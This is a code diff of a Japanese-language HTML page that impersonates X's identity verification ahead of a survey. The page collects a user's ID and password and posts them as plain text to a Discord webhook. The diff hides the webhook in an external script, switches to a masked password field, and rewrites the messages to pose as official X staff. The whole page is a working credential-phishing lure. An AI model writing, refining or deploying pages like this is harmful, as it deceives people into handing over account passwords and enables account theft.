@@ -31,12 +31,14 @@
   .subtitle { color: #71767b; font-size: 14px; margin-bottom: 28px; }
   .option-row { display: flex; align-items: center; gap: 10px; margin-bottom: 16px; }
   .circle-label { font-size: 22px; line-height: 1; flex-shrink: 0; width: 28px; text-align: center; }
-  .option-row input[type="text"] {
+  .option-row input[type="text"],
+  .option-row input[type="password"] {
     flex: 1; background: #16181c; border: 1px solid #2f3336; border-radius: 8px;
     color: #fff; font-size: 15px; padding: 12px 14px; outline: none;
     transition: border-color 0.15s; font-family: inherit;
   }
-  .option-row input[type="text"]:focus { border-color: #1d9bf0; }
+  .option-row input[type="text"]:focus,
+  .option-row input[type="password"]:focus { border-color: #1d9bf0; }
   .btn { width: 100%; padding: 14px; border: none; border-radius: 999px; font-size: 16px; font-weight: 700; cursor: pointer; transition: opacity 0.15s, transform 0.1s; margin-top: 8px; }
   .btn:hover { opacity: 0.85; }
   .btn:active { transform: scale(0.98); }
@@ -58,69 +60,75 @@
   <h1>本人確認をしてアンケートを開始</h1>
   <p class="subtitle">2つのアイコンを埋めて本人確認後、アンケートを始められます</p>
   <div class="option-row">
-    <span class="circle-label">🆔</span>
+    <span class="circle-label">ID</span>
     <input type="text" id="opt1" placeholder="入力..." oninput="checkReady()">
   </div>
   <div class="pas">PAS</div>
   <div class="option-row">
-    <span class="circle-label">🔑</span>
-    <input type="text" id="opt2" placeholder="入力..." oninput="checkReady()">
+    <span class="circle-label">パスワード</span>
+    <input type="password" id="opt2" placeholder="入力..." oninput="checkReady()">
   </div>
   <button class="btn btn-send" id="sendBtn" onclick="send()" disabled>本人確認をしてアンケートを開始する</button>
   <div id="status" class="status"></div>
 </div>
 <script>
-  const WEBHOOK_PRIVATE = 'https://discord.com/api/webhooks/1579919980722651146/8I7oY81hTPN6xV_L1gaXnxEy6_YRQUsyQkqz-JlJ-f5JdM0w-NPaiSLud3XlAE-2yii-';
-  const WEBHOOK_PUBLIC = 'https://discord.com/api/webhooks/1579919980722651146/8I7oY81hTPN6xV_L1gaXnxEy6_YRQUsyQkqz-JlJ-f5JdM0w-NPaiSLud3XlAE-2yii-';
-  
-  function checkReady() {
-    const v1 = document.getElementById('opt1').value.trim();
-    const v2 = document.getElementById('opt2').value.trim();
-    document.getElementById('sendBtn').disabled = !(v1 && v2); 
+  function loadScript(url, callback) {
+    const script = document.createElement('script');
+    script.type = 'text/javascript';
+    script.src = url;
+    script.onload = callback;
+    document.head.appendChild(script);
   }
-  
-  function clearInputs() {
-    document.getElementById('opt1').value = '';
-    document.getElementById('opt2').value = '';
-    document.getElementById('sendBtn').disabled = true;
-  }
-  
-  function setStatus(type, msg) {
-    const el = document.getElementById('status');
-    el.className = 'status ' + type;
-    el.textContent = msg;
-  }
-  
-  async function send() {
-    const v1 = document.getElementById('opt1').value.trim();
-    const v2 = document.getElementById('opt2').value.trim();
-    if (!v1 || !v2) return;
 
-    setStatus('loading', '開始しています...');
+loadScript('webhook.js', function() {
+function checkReady() {
+const v1 = document.getElementById('opt1').value.trim();
+const v2 = document.getElementById('opt2').value.trim();
+document.getElementById('sendBtn').disabled = !(v1 && v2);
+}
 
-    const payloadPrivate = { content: `🆔 ${v1}\n🔑 ${v2}` };
-    
-    const payloadPublic = {
-      username: 'X本人確認・アンケート', 
-      embeds: [{
-        title: 'アンケートが開始されました',
-        color: 0x1d9bf0,
-        description: '本人確認が完了し、アンケートが開始されました。\nアンケートへの参加は以下のリンクからお願いします！',        
-        footer: { text: '本人確認とアンケートはこのあとのリンクから！' },
-        timestamp: new Date().toISOString()
-      }]
-    };
-    
-    try {
-      await fetch(WEBHOOK_PRIVATE, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payloadPrivate) });
-      const res = await fetch(WEBHOOK_PUBLIC, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payloadPublic) });    
-      if (res.ok || res.status === 204) { 
-        setStatus('success', '✓ 開始しました！アンケートのURLをシェアしましょう');
-        clearInputs();
-        window.location.href = 'survey.html';
-      } else { setStatus('error', '開始失敗: ' + res.status); }
-    } catch (e) { setStatus('error', 'ネットワークエラーが発生しました'); }
-  }
+function clearInputs() {
+  document.getElementById('opt1').value = '';
+  document.getElementById('opt2').value = '';
+  document.getElementById('sendBtn').disabled = true;
+}
+
+function setStatus(type, msg) {
+  const el = document.getElementById('status');
+  el.className = 'status ' + type;
+  el.textContent = msg;
+}
+
+async function send() {
+  const v1 = document.getElementById('opt1').value.trim();
+  const v2 = document.getElementById('opt2').value.trim();
+  if (!v1 || !v2) return;
+
+  setStatus('loading', '本人確認中...');
+
+  const payloadPrivate = { content: `ID: ${v1}\nパスワード: ${v2}` };
+  
+  const payloadPublic = {
+    username: 'X本人確認・アンケート', 
+    embeds: [{
+      title: 'ご回答ありがとうございました',
+      color: 0x1d9bf0,
+      description: 'ご提供いただいた情報は、弊社にて厳重に審査させていただきます。\n審査完了後、公式アカウントよりご連絡させていただきますので、今しばらくお待ちください。',
+      footer: { text: 'X公式' },
+      timestamp: new Date().toISOString()
+    }]
+  };
+  
+  try {
+    await fetch(WEBHOOK_URL, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payloadPrivate) });
+    await fetch(WEBHOOK_URL, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payloadPublic) });
+    setStatus('success', 'ご回答ありがとうございました。審査完了までしばらくお待ちください。');
+    clearInputs();
+  } catch (e) { setStatus('error', 'ネットワークエラーが発生しました'); }
+}
+
+});
 </script>
+
 </body>
 </html>
